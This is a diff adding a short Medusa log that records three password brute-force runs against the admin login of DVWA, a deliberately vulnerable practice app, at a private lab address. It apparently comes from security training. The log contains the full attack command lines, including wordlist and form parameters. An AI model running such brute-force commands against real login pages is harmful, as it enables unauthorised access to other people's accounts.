@@ -1,0 +1,9 @@
+# Medusa v.2.3 (2026-12-20 18:10:37)
+# medusa -h 192.168.56.102 -u admin -P wordlists/pass_dvwa.txt -M web-form -m FORM:username=^USER^&password=^PASS^&Login=Login -m FORM-DATA:post -m URL:/dvwa/login.php -m DENY-SIGNAL:Login failed -t 4 -f -O logs/dvwa_attack.log 
+# Medusa has finished (2026-12-20 18:10:37).
+# Medusa v.2.3 (2026-12-20 18:13:53)
+# medusa -h 192.168.56.102 -u admin -P wordlists/pass_dvwa.txt -M web-form -m FORM:/dvwa/login.php -m FORM-DATA:post?username=^USER^&password=^PASS^&Login=Login -m DENY-SIGNAL:Login failed -t 4 -f -O logs/dvwa_attack.log 
+# Medusa has finished (2026-12-20 18:13:54).
+# Medusa v.2.3 (2026-12-20 18:18:02)
+# medusa -h 192.168.56.102 -u admin -P wordlists/pass_dvwa.txt -M web-form -m FORM:/dvwa/login.php -m FORM-DATA:post?username=^USER^&password=^PASS^&Login=Login -m DENY-SIGNAL:Username or password incorrect -t 4 -f -O logs/dvwa_attack.log 
+# Medusa has finished (2026-12-20 18:18:02).
